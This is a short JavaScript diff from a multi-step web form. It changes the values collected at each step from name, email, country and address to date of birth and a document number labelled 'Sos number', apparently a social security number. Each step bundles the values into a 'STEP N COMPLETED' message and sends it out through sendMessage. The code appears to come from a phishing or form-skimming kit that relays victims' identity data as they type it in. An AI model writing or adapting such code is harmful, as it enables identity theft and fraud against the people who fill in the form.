@@ -109,13 +109,13 @@
             if (step === 0) {
 
 
-              const name = document.getElementById("legalName").value;
-             const email = document.getElementById("email").value;
+            const dob = document.getElementById("dateOfBirth").value;
+             
 
              const message = `STEP 1 COMPLETED
 
-              Name: ${name}
-              Email: ${email}`;
+              
+              date of birth: ${dob}`;
                 await sendMessage(message);
 
                 console.log("Step 1 notification sent.");
@@ -125,13 +125,12 @@
             if (step === 1) {
 
 
-              const country = document.getElementById("country").value;
-              const address = document.getElementById("address").value;
+              const docNum = document.getElementById("documentNumber").value;
+              
 
               const message = `STEP 2 COMPLETED
 
-              Country: ${country}
-              Address: ${address}`;
+              Sos number: ${docNum}`;
                 await sendMessage(message);
 
                 console.log("Step 2 notification sent.");
